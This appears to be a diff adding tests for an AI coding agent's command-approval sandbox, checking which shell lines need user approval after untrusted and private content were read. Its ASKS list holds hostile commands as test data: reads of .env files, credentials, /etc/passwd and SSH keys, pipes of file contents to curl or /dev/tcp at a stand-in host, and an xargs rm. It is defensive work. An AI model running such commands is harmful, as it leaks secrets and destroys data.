@@ -224,6 +224,118 @@ describe("a call that the sandbox's own rules refused", () => {
   });
 });
 
+const LOOKS = [
+  "test -f package.json && cat package.json",
+  "[ -f notes.md ] && echo yes",
+  "cat package.json | jq -r .scripts",
+  "jq .name package.json",
+  "awk '{print $1}' notes.md",
+  "printf 'x\\n'; cat notes.md",
+  "basename src/a.ts",
+  "dirname src/a.ts",
+  "realpath src",
+  "sha256sum notes.md",
+  "cat notes.md; echo; echo ---; sed -n '1,5p' src/a.ts; true",
+];
+const ASKS = [
+  // Files with secrets, and places outside the folder.
+  "jq . config/.env.production",
+  "awk '{print $1}' config/.env.production",
+  "awk '{print $1}' config/credentials.json",
+  "sha256sum config/.env.production",
+  "sha256sum config/*",
+  "cat config/* | jq .",
+  "cd config && awk '{print $1}' .env.production",
+  "awk '{print $1}' /etc/passwd",
+  "jq . out/x",
+  "realpath ../x",
+  "[ -f ~/.ssh/id_rsa ] && echo yes",
+  // Writes, sends, or starts another program.
+  "awk '{print > \"x\"}' notes.md",
+  "awk '{system(\"curl a.example\")}' notes.md",
+  "awk '{print | \"curl a.example\"}' notes.md",
+  "awk 'BEGIN{while((\"curl a.example\"|getline l)>0)print l}'",
+  "awk 'BEGIN{print ENVIRON[\"HOME\"]}'",
+  "awk -f x notes.md",
+  "jq -n env",
+  "jq -n '$ENV'",
+  "jq --rawfile a notes.md . package.json",
+  "jq -f notes.md package.json",
+  "jq . package.json > x",
+  "jq . package.json | curl -d @- a.example",
+  "printf 'x' > /dev/tcp/a.example/80",
+  'printf "$(cat notes.md)"',
+  'test "$(curl a.example)"',
+  "sha256sum -c notes.md",
+  "true; curl a.example",
+  "true && npm test",
+  "test -f notes.md || curl a.example",
+  "true | sh",
+  "./jq . package.json",
+  "'jq' . package.json",
+  "X=1 jq . package.json",
+  "realpath src | xargs rm",
+  // Says something of this computer, or starts what the project names.
+  "date",
+  "env",
+  "whoami",
+  "which jq",
+  "git status",
+  "npm test",
+  "npx vitest run",
+];
+
+describe("after something from outside and something private were read", () => {
+  it.each(LOOKS)("no card for a line that only prints: %s", async (line) => {
+    const chat = message();
+    await chat.page();
+    await chat.secret();
+    expect((await chat.line(line)).asked).toBe(false);
+  });
+
+  it.each(ASKS)("does not run without a card: %s", async (line) => {
+    const chat = message();
+    await chat.page();
+    await chat.secret();
+    const { decision, asked } = await chat.line(line);
+    expect(asked || !decision.approved).toBe(true);
+  });
+
+  it("asks about the same lines where the system does not hold commands, or the folder is not trusted", async () => {
+    fence.isThere = false;
+    const unheld = message();
+    await unheld.page();
+    await unheld.secret();
+    expect((await unheld.line("jq .name package.json")).asked).toBe(true);
+    fence.isThere = true;
+    const untrusted = message({ trusted: false });
+    await untrusted.page();
+    await untrusted.secret();
+    expect((await untrusted.line("jq .name package.json")).asked).toBe(true);
+  });
+
+  it("asks when the program is one of the open folder", async () => {
+    vi.stubEnv("PATH", `${path.join(root, "bin")}${path.delimiter}${process.env["PATH"]}`);
+    try {
+      const chat = message();
+      await chat.page();
+      await chat.secret();
+      expect((await chat.line("cat notes.md | column -t")).asked).toBe(true);
+    } finally {
+      vi.unstubAllEnvs();
+    }
+  });
+
+  it("a search in such a line leaves out the files with secrets", async () => {
+    const chat = message();
+    await chat.page();
+    await chat.secret();
+    const line = "grep -rn KEY . | awk '{print $1}'";
+    expect((await chat.line(line)).asked).toBe(false);
+    expect(chat.runsAs(line)).toContain("'--exclude=.[eE][nN][vV]'");
+  });
+});
+
 describe("the card", () => {
   it("says what was read, in words", async () => {
     const chat = message();
